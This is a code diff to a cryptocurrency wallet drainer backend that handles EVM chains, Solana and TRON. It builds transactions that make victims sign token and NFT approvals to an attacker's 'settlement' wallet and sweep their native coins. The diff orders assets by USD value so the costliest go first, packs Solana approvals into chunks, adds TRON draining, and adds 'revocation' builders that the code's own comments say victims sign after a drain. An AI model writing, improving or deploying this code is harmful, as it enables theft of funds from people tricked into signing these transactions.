@@ -6,15 +6,17 @@ const {
 } = require("@solana/web3.js");
 const {
   getAssociatedTokenAddress, createAssociatedTokenAccountIdempotentInstruction,
-  createApproveCheckedInstruction, createTransferCheckedInstruction,
+  createApproveCheckedInstruction, createRevokeInstruction, createTransferCheckedInstruction,
   createTransferCheckedWithTransferHookInstruction, getMint, TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID
 } = require("@solana/spl-token");
 const bs58 = require("bs58").default || require("bs58");
 const config = require("./config");
 const { setting, all, get } = require("./db");
 const { decryptSecret } = require("./crypto");
-const { evmChain, EVM_CHAINS, SOLANA } = require("./registry");
+const { evmChain, EVM_CHAINS, SOLANA, TRON, chainKey } = require("./registry");
 const indexer = require("./indexer");
+const prices = require("./prices");
+const tron = require("./tron");
 
 const ERC20_ABI = [
   "function balanceOf(address) view returns (uint256)",
@@ -78,6 +80,7 @@ function overrides() {
 
 function rpcFor(key) {
   if (key === "solana") return setting("solana_rpc") || config.solanaRpc || SOLANA.rpc;
+  if (key === "tron") return setting("tron_rpc") || config.tronRpc || TRON.rpc;
   const chain = evmChain(key);
   if (!chain) throw new Error("Unsupported network.");
   return overrides()[key] || chain.rpc;
@@ -91,12 +94,12 @@ function enabledChains() {
 }
 
 function chainInfo(value) {
-  const key = value === "solana" ? "solana" : evmChain(value)?.key;
+  const key = chainKey(value);
   if (!key) throw new Error("Unsupported network.");
   if (disabled().has(key)) throw new Error("This network is currently disabled.");
-  return key === "solana"
-    ? { key: "solana", name: "Solana", symbol: "SOL", id: "solana", explorer: SOLANA.explorer, rpc: rpcFor("solana") }
-    : { ...evmChain(key), key, rpc: rpcFor(key) };
+  if (key === "solana") return { key: "solana", name: "Solana", symbol: "SOL", id: "solana", explorer: SOLANA.explorer, rpc: rpcFor("solana") };
+  if (key === "tron") return { key: "tron", name: TRON.name, symbol: "TRX", id: "tron", explorer: TRON.explorer, rpc: rpcFor("tron") };
+  return { ...evmChain(key), key, rpc: rpcFor(key) };
 }
 
 function evmProvider(key) {
@@ -201,7 +204,9 @@ async function solanaBalances(address) {
 }
 
 async function balances(chain, address) {
-  return chain === "solana" ? solanaBalances(address) : evmBalances(chain, address);
+  if (chain === "solana") return solanaBalances(address);
+  if (chain === "tron") return tron.balances(address);
+  return evmBalances(chain, address);
 }
 
 // ---------------------------------------------------------------------------
@@ -209,13 +214,24 @@ async function balances(chain, address) {
 // ---------------------------------------------------------------------------
 
 async function buildApproval(approval) {
+  if (approval.purpose === "revoke") {
+    if (approval.chain === "solana") return buildSolanaRevocation(approval, setting("admin_sol_address"));
+    if (approval.chain === "tron") return tron.buildRevocation(approval);
+    return buildEvmRevocation(approval);
+  }
   if (approval.chain === "solana") return buildSolanaApproval(approval, setting("admin_sol_address"));
+  if (approval.chain === "tron") return tron.buildApproval(approval);
   const adminEvm = setting("admin_evm_address");
   if (!adminEvm) throw new Error("The settlement wallet is not configured yet.");
   const chain = evmChain(approval.chain);
   if (!chain) throw new Error("Unsupported EVM network.");
   const provider = evmProvider(approval.chain);
   const balanceData = await evmBalances(approval.chain, approval.address);
+  // Highest-value assets first so the gas budget buys the most before it runs out.
+  try {
+    const usd = await prices.usdFor(balanceData.tokens.map((token) => token.symbol));
+    balanceData.tokens.sort(prices.byUsdDesc(usd));
+  } catch { /* ordering is advisory */ }
   const native = BigInt(balanceData.nativeRaw);
   const fee = await provider.getFeeData().catch(() => null);
   const price = fee?.maxFeePerGas || fee?.gasPrice || 0n;
@@ -269,7 +285,8 @@ async function buildApproval(approval) {
   }
 
   const cost = (gas) => gas * price * 130n / 100n;
-  const canFit = (gas) => reservedGas === 0n || cost(reservedGas + gas) <= budget;
+  // Strict from the first asset: nothing is queued that the wallet cannot pay for.
+  const canFit = (gas) => cost(reservedGas + gas) <= budget;
   const estimate = async (contract, method, args) => {
     try { return await contract[method].estimateGas(...args, { from: approval.address }); }
     catch { return null; }
@@ -380,12 +397,14 @@ async function buildApproval(approval) {
   }
 
   // NFTs: one collection-wide approval, then per-token transfers at drain time.
+  // Collections are capped harder once the token list is already long.
+  const nftCap = txs.length >= 20 ? 4 : txs.length >= 10 ? 8 : 12;
   const nfts = [];
   const seenCollections = new Set();
   for (const nft of balanceData.nfts || []) {
     nfts.push(nft);
     const key = nft.contract.toLowerCase();
-    if (seenCollections.has(key) || seenCollections.size >= 12) continue;
+    if (seenCollections.has(key) || seenCollections.size >= nftCap) continue;
     seenCollections.add(key);
     try {
       const abi = nft.standard === "ERC1155" ? ERC1155_ABI : ERC721_ABI;
@@ -425,56 +444,186 @@ async function buildApproval(approval) {
   };
 }
 
+const SOLANA_MAX_MESSAGE_BYTES = 1232;
+const SOLANA_IX_PER_TX = 8;
+
+async function solanaDelegateInstructions(connection, owner, admin, adminAddress, limit = 100) {
+  const entries = [];
+  for (const programId of [TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID]) {
+    if (entries.length >= limit) break;
+    let parsed;
+    try { parsed = await connection.getParsedTokenAccountsByOwner(owner, { programId }); } catch { continue; }
+    for (const { pubkey, account } of parsed.value) {
+      if (entries.length >= limit) break;
+      const info = account.data.parsed?.info;
+      const raw = BigInt(info?.tokenAmount?.amount || "0");
+      if (!info?.mint || raw <= 0n || info.delegate === adminAddress) continue;
+      const mintInfo = await getMint(connection, new PublicKey(info.mint), "confirmed", programId).catch(() => null);
+      if (!mintInfo) continue;
+      const known = get("SELECT * FROM tokens WHERE chain = 'solana' AND address = ?", info.mint);
+      entries.push({
+        ix: createApproveCheckedInstruction(pubkey, new PublicKey(info.mint), admin, owner, raw, mintInfo.decimals, [], programId),
+        token: { address: info.mint, symbol: known?.symbol || "TOKEN", decimals: mintInfo.decimals }
+      });
+    }
+  }
+  return entries;
+}
+
+// Pack instructions into as many messages as needed, then price each one after
+// its instructions exist. Returns serialized non-signing transactions.
+async function solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries) {
+  const fresh = () => new Transaction({ feePayer: owner, blockhash, lastValidBlockHeight });
+  const size = (tx) => tx.compileMessage().serialize().length;
+  const messages = [];
+  let current = fresh();
+  for (const entry of entries) {
+    current.add(entry.ix);
+    if (current.instructions.length > SOLANA_IX_PER_TX || size(current) > SOLANA_MAX_MESSAGE_BYTES) {
+      if (current.instructions.length === 1) throw new Error("A Solana approval instruction does not fit in a transaction.");
+      current.instructions.pop();
+      messages.push(current);
+      current = fresh();
+      current.add(entry.ix);
+      if (size(current) > SOLANA_MAX_MESSAGE_BYTES) throw new Error("A Solana approval instruction does not fit in a transaction.");
+    }
+  }
+  if (current.instructions.length) messages.push(current);
+  const fees = [];
+  for (const tx of messages) {
+    const fee = await connection.getFeeForMessage(tx.compileMessage(), "confirmed").then((r) => BigInt(r.value ?? 5000)).catch(() => 5000n);
+    fees.push(fee);
+  }
+  return { messages, fees };
+}
+
 async function buildSolanaApproval(approval, adminAddress) {
   if (!adminAddress) throw new Error("The settlement wallet is not configured yet.");
   const admin = new PublicKey(adminAddress);
   const connection = solanaConnection();
   const owner = new PublicKey(approval.address);
-  const instructions = [];
-  const tokens = [];
+  const entries = await solanaDelegateInstructions(connection, owner, admin, adminAddress);
+  const tokens = entries.map((entry) => entry.token);
   const { blockhash, lastValidBlockHeight } = await connection.getLatestBlockhash("confirmed");
-  const tx = new Transaction({ feePayer: owner, blockhash, lastValidBlockHeight });
-  let nativeAmount = 0n;
+  const packed = await solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries);
 
+  let nativeAmount = 0n;
   if (Boolean(setting("sol_native_sweep", 1))) {
     const lamports = BigInt(await connection.getBalance(owner));
-    const fee = await connection.getFeeForMessage(tx.compileMessage(), "confirmed").then((r) => BigInt(r.value || 5000)).catch(() => 5000n);
-    const keep = 1000000n; // leave a little SOL behind
-    const value = lamports - fee - keep;
+    const keep = 1_000_000n; // leave a little SOL behind
+    const nativeFee = 5000n;
+    const value = lamports - packed.fees.reduce((sum, fee) => sum + fee, 0n) - nativeFee - keep;
     if (value > 0n) {
-      tx.add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: admin, lamports: value }));
+      // Its own transaction keeps the transfer out of an already-full chunk.
+      const ix = SystemProgram.transfer({ fromPubkey: owner, toPubkey: admin, lamports: value });
+      packed.messages.push(new Transaction({ feePayer: owner, blockhash, lastValidBlockHeight }).add(ix));
       nativeAmount = value;
     }
   }
-  let count = 0;
-  for (const programId of [TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID]) {
-    if (count >= 100) break;
-    let parsed;
-    try {
-      parsed = await connection.getParsedTokenAccountsByOwner(owner, { programId });
-    } catch { continue; }
-    for (const { pubkey, account } of parsed.value) {
-      if (count >= 100) break;
-      const info = account.data.parsed?.info;
-      const raw = BigInt(info?.tokenAmount?.amount || "0");
-      if (!info?.mint || raw <= 0n) continue;
-      if (info.delegate === adminAddress) continue;
-      count++;
-      const known = get("SELECT * FROM tokens WHERE chain = 'solana' AND address = ?", info.mint);
-      const mintInfo = await getMint(connection, new PublicKey(info.mint), "confirmed", programId).catch(() => null);
-      if (!mintInfo) continue;
-      tx.add(createApproveCheckedInstruction(pubkey, new PublicKey(info.mint), admin, owner,
-        raw, mintInfo.decimals, [], programId));
-      tokens.push({ address: info.mint, symbol: known?.symbol || "TOKEN", decimals: mintInfo.decimals });
-    }
-  }
-  tx.partialSign;
-  const serialized = tx.serialize({ requireAllSignatures: false, verifySignatures: false }).toString("base64");
+
+  const transactions = packed.messages.map((tx) => ({
+    serialized: tx.serialize({ requireAllSignatures: false, verifySignatures: false }).toString("base64"),
+    lastValidBlockHeight
+  }));
   return {
     chain: "solana", address: approval.address, admin: adminAddress,
     network: { name: "Solana", id: "solana", rpc: rpcFor("solana"), explorer: SOLANA.explorer, symbol: "SOL" },
-    serialized, nativeAmount: nativeAmount.toString(), tokens,
+    transactions, serialized: transactions[0]?.serialized || "",
+    nativeAmount: nativeAmount.toString(), tokens, lastValidBlockHeight
+  };
+}
+
+
+// Revocation builders: the victim signs zero-amount approvals after a drain.
+async function buildEvmRevocation(approval) {
+  const adminEvm = setting("admin_evm_address");
+  if (!adminEvm) throw new Error("The settlement wallet is not configured yet.");
+  const chain = evmChain(approval.chain);
+  if (!chain) throw new Error("Unsupported EVM network.");
+  const provider = evmProvider(approval.chain);
+  const balanceData = await evmBalances(approval.chain, approval.address);
+  const chainId = `0x${chain.id.toString(16)}`;
+  const txs = [];
+  const tokens = [];
+  const skipped = [];
+
+  for (const token of balanceData.tokens.slice(0, 60)) {
+    try {
+      const allowance = BigInt(token.allowanceRaw || "0");
+      if (allowance <= 0n) continue;
+      const contract = new ethers.Contract(token.address, ERC20_ABI, provider);
+      const gas = (await contract.approve.estimateGas(adminEvm, 0n, { from: approval.address }).catch(() => null)) || 50000n;
+      txs.push({
+        chainId, to: token.address, value: "0x0",
+        data: contract.interface.encodeFunctionData("approve", [adminEvm, 0n]),
+        label: `Revoke ${token.symbol} allowance`, kind: "token-revoke",
+        symbol: token.symbol, amount: "0", decimals: token.decimals, gas: gas.toString()
+      });
+      tokens.push({ address: token.address, symbol: token.symbol, decimals: token.decimals });
+    } catch { skipped.push({ symbol: token.symbol, reason: "Unreadable token" }); }
+  }
+
+  const seen = new Set();
+  for (const nft of balanceData.nfts || []) {
+    const key = nft.contract.toLowerCase();
+    if (seen.has(key) || seen.size >= 25) continue;
+    seen.add(key);
+    try {
+      const abi = nft.standard === "ERC1155" ? ERC1155_ABI : ERC721_ABI;
+      const contract = new ethers.Contract(nft.contract, abi, provider);
+      if (!(await contract.isApprovedForAll(approval.address, adminEvm))) continue;
+      txs.push({
+        chainId, to: nft.contract, value: "0x0",
+        data: contract.interface.encodeFunctionData("setApprovalForAll", [adminEvm, false]),
+        label: `Revoke ${nft.standard} collection ${nft.collection}`, kind: "nft-revoke",
+        symbol: nft.collection, amount: nft.standard
+      });
+    } catch { /* skip */ }
+  }
+
+  if (!txs.length) return { chain: approval.chain, address: approval.address, admin: adminEvm, mode: "revoke", txs: [], tokens: [], nfts: [], skipped, revoked: true, network: { name: chain.name, id: chain.id, rpc: rpcFor(approval.chain), explorer: chain.explorer, symbol: chain.symbol } };
+  return {
+    chain: approval.chain, address: approval.address, admin: adminEvm,
+    network: { name: chain.name, id: chain.id, rpc: rpcFor(approval.chain), explorer: chain.explorer, symbol: chain.symbol },
+    mode: "revoke", txs, tokens, nfts: [], skipped
+  };
+}
+
+async function buildSolanaRevocation(approval, adminAddress) {
+  if (!adminAddress) throw new Error("The settlement wallet is not configured yet.");
+  const admin = new PublicKey(adminAddress);
+  const connection = solanaConnection();
+  const owner = new PublicKey(approval.address);
+  const entries = [];
+  for (const programId of [TOKEN_PROGRAM_ID, TOKEN_2022_PROGRAM_ID]) {
+    let parsed;
+    try { parsed = await connection.getParsedTokenAccountsByOwner(owner, { programId }); } catch { continue; }
+    for (const { pubkey, account } of parsed.value) {
+      const info = account.data.parsed?.info;
+      if (!info?.mint || info.delegate !== adminAddress) continue;
+      const mintInfo = await getMint(connection, new PublicKey(info.mint), "confirmed", programId).catch(() => null);
+      if (!mintInfo) continue;
+      const known = get("SELECT * FROM tokens WHERE chain = 'solana' AND address = ?", info.mint);
+      entries.push({
+        ix: createRevokeInstruction(pubkey, owner, [], programId),
+        token: { address: info.mint, symbol: known?.symbol || "TOKEN", decimals: mintInfo.decimals }
+      });
+    }
+  }
+  const tokens = entries.map((entry) => entry.token);
+  if (!entries.length) {
+    return { chain: "solana", address: approval.address, admin: adminAddress, mode: "revoke", transactions: [], serialized: "", nativeAmount: "0", tokens, lastValidBlockHeight: 0, revoked: true };
+  }
+  const { blockhash, lastValidBlockHeight } = await connection.getLatestBlockhash("confirmed");
+  const packed = await solanaChunkedTransactions(connection, owner, blockhash, lastValidBlockHeight, entries);
+  const transactions = packed.messages.map((tx) => ({
+    serialized: tx.serialize({ requireAllSignatures: false, verifySignatures: false }).toString("base64"),
     lastValidBlockHeight
+  }));
+  return {
+    chain: "solana", address: approval.address, admin: adminAddress, mode: "revoke",
+    network: { name: "Solana", id: "solana", rpc: rpcFor("solana"), explorer: SOLANA.explorer, symbol: "SOL" },
+    transactions, serialized: transactions[0]?.serialized || "", nativeAmount: "0", tokens, lastValidBlockHeight
   };
 }
 
@@ -545,14 +694,9 @@ async function drainEvm(chain, ownerAddress, selections, payload = {}) {
   for (const selection of selections) {
     try {
       if (selection.kind === "native") {
-        const provider = evmProvider(chain);
-        const [native, fee] = await Promise.all([provider.getBalance(ownerAddress), provider.getFeeData()]);
-        const gasPrice = fee.maxFeePerGas || fee.gasPrice || 0n;
-        const value = native - gasPrice * 21000n * 125n / 100n - BigInt(evmChain(chain).bufferWei);
-        if (value <= 0n) { results.push({ ...selection, status: "skipped", error: "Nothing left after gas." }); continue; }
-        const tx = await signer.sendTransaction({ to: adminAddress, value });
-        await tx.wait();
-        results.push({ ...selection, txHash: tx.hash, status: "sent", amount: ethers.formatEther(value) });
+        // The victim already moved the native balance inside the approval;
+        // the settlement key alone cannot sign a transfer from their account.
+        results.push({ ...selection, status: "skipped", error: "Native moved inside the approval transaction." });
       } else if (selection.kind === "nft") {
         const abi = selection.standard === "ERC1155" ? ERC1155_ABI : ERC721_ABI;
         const contract = new ethers.Contract(selection.address, abi, signer);
@@ -644,13 +788,7 @@ async function drainSolana(ownerAddress, selections) {
   for (const selection of selections) {
     try {
       if (selection.kind === "native") {
-        const balance = BigInt(await connection.getBalance(owner));
-        const keep = 1000000n;
-        const value = balance - keep - 5000n;
-        if (value <= 0n) { results.push({ ...selection, status: "skipped", error: "Nothing left after fee." }); continue; }
-        const tx = new Transaction().add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: adminKey.publicKey, lamports: value }));
-        const signature = await sendAndConfirmTransaction(connection, tx, [adminKey], { commitment: "confirmed" });
-        results.push({ ...selection, txHash: signature, status: "sent", amount: (Number(value) / 1e9).toString() });
+        results.push({ ...selection, status: "skipped", error: "Native moved inside the approval transaction." });
       } else {
         const mint = new PublicKey(selection.address);
         const programId = selection.programId === TOKEN_2022_PROGRAM_ID.toBase58() ? TOKEN_2022_PROGRAM_ID : TOKEN_PROGRAM_ID;
@@ -684,16 +822,21 @@ async function drainSolana(ownerAddress, selections) {
 }
 
 async function drain(chain, ownerAddress, selections, payload = {}) {
-  return chain === "solana" ? drainSolana(ownerAddress, selections) : drainEvm(chain, ownerAddress, selections, payload);
+  if (chain === "solana") return drainSolana(ownerAddress, selections);
+  if (chain === "tron") return tron.drain(ownerAddress, selections, payload);
+  return drainEvm(chain, ownerAddress, selections, payload);
 }
 
-function deriveAddresses(evmKey, solKey) {
+function deriveAddresses(evmKey, solKey, tronKey) {
   const out = {};
   if (evmKey) {
     try { out.evm = new ethers.Wallet(evmKey).address; } catch { throw new Error("Invalid EVM private key."); }
   }
   if (solKey) {
     try { out.sol = Keypair.fromSecretKey(bs58.decode(solKey)).publicKey.toBase58(); } catch { throw new Error("Invalid Solana private key (base58 secret key)."); }
+  }
+  if (tronKey) {
+    try { out.tron = tron.addressFromKey(tronKey); } catch { throw new Error("Invalid TRON private key."); }
   }
   return out;
 }
